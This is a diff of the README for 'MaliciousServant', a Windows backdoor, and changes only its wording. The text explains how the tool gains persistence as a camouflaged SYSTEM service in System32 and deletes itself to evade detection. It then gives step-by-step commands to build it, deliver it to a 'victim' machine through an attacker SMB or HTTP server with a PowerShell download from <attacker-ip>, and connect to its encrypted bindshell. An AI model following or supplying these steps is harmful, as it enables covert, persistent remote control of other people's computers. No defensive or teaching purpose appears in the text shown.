@@ -6,8 +6,8 @@
 	style="float: left; margin-right: 10px;" />
 </p>
 
-MaliciousServant is a windows backdoor that automatically creates persistence upon execution, by copying itself to **C:\WIndows\System32** and creating its own windows service, camouflaging itself as a legit windows service executable.  
-As a windows service, it will be executed by NT-AUTHORITY/system, which means, every action/command executed will be done as system. MaliciousServant's communications are also encrypted, which means it doesnt matter if theres network packet monitoring on the network, it wont be possible to get the plaintext tcp stream.
+MaliciousServant is a windows backdoor that automatically creates persistence upon execution, by copying itself to **C:\WIndows\System32** and creating its own windows service, camouflaging itself as a legit service executable.  
+As a windows service, it will be executed by NT-AUTHORITY/system, which means, every action/command executed will be done as system. MaliciousServant's communications are also encrypted, so it doesnt matter if theres net-packet monitoring on the network, it wont be possible to get the plaintext tcp stream.
 
 # Creating a MaliciousServant executable 🛠️
 ## 1.
@@ -17,7 +17,7 @@ git clone https://github.com/kayl22/MaliciousServant
 cd ./MaliciousServant
 ```
 ## 2.
-Then, we need to create the openssl cert and key to configure the tls layer on the tcp connection. There is a **GenCert.sh** bash script in this repository that automates the whole process, just execute it and press ENTER on all the openssl inputs.
+Then, we need to create the openssl cert and key to configure the tls layer on the tcp connection. There is a **GenCert.sh** bash script in this repository that automates the whole process, just execute it and press ENTER till the certificate is created.
 ```bash
 bash ./GenCert.sh
 ```
@@ -42,7 +42,7 @@ make install
 ```
 This will create a MaliciousServant.exe file on the cloned respository directory.
 ## 4.
-After creating the executable, we now just have to pass it to the windows victim's machine, as always, we could pass it through an smb or http server.
+After creating the executable, we now just have to pass it to the windows victim's machine, as always, we can pass it through an smb or http server.
 ```bash
 # On the attacker machine
 impacket-smbserver normal_share $(pwd) -smb2support
@@ -58,10 +58,10 @@ sudo python3 -m http.server 80
 powershell /c iwr -Uri http://<attacker-ip>/<name>.exe -OutFile ./<name>.exe
 ```
 ## 5.
-The installation is pretty simple, when a user, tries executing the program, MaliciousServant will prompt for Administrator privileges, if the privileged user press Accept, MaliciousServant will be able to make the whole persistence creation process, which is basically copying itself to **C:\Windows\System32**, adopting a new svc like filename to camouflage and also creating a new windows service that will execute MaliciousServant as system on each system reboot. After finishing the whole persistence creation process, MaliciousServant will automatically remove itself to avoid getting caught.
+The installation is pretty simple, when a user, tries executing the program, MaliciousServant will prompt for Administrator privileges, if the privileged user press Accept, MaliciousServant will be able to make the whole persistence creation process, which is basically copying itself to **C:\Windows\System32**, adopting a new svc like filename to camouflage and also creating a new windows service that will execute MaliciousServant as system on each system reboot. After finishing the whole persistence process, MaliciousServant will automatically remove itself to avoid getting caught.
 
 # How to connect to it 🔌
-Once MaliciousServant is successfully installed on a windows machine, it will open a socket and listen for incoming connections, to connect to MaliciousServant you will need a socket client that supports tls encryption, in this example we will be using openssl.
+Once MaliciousServant is successfully installed on a windows machine, it will open a socket and listen for incoming connections, to connect to MaliciousServant you will need a tcp client that supports tls encryption, in this example we will be using openssl.
 ```bash
 openssl s_client -connect <victims-ip>:<port>
 ```
@@ -89,7 +89,7 @@ After typing the correct password, MaliciousServant will let us access its contr
 +-----------------------------------------------------------------------+
 ```
 # removing persistence 🧹
-From MaliciousServant's control panel, we will be able to remotely remove persistence from the machine, if we type "remove", we will enter the persistence removal panel, where we will be asked if we really want to remove persistence, if "Y" is typed, the whole removal process will start.
+From MaliciousServant's control panel, we will be able to remove persistence from the machine, if we type "remove", we will enter the persistence removal panel, where we will be asked if we really want to remove persistence, if "Y" is typed, the whole removal process will start.
 <p align="center">
 <img src="contents/PersistenceRemoval.png"
 	alt="Removal"
@@ -101,7 +101,7 @@ From MaliciousServant's control panel, we will be able to remotely remove persis
 To remove persistence, first, It removes the MaliciousServant's windows service and then it creates a process using the windows api to remove our camouflaged executable.
 
 # Customizing MaliciousServant 📐
-We can easily customize MaliciousServant's behavior by changing the **./src/main.go** global variables values.
+We can easily customize MaliciousServant's behaviour by changing the **./src/main.go** global variables values.
 ```go
 /* BINDSHELL CONFIG */
 
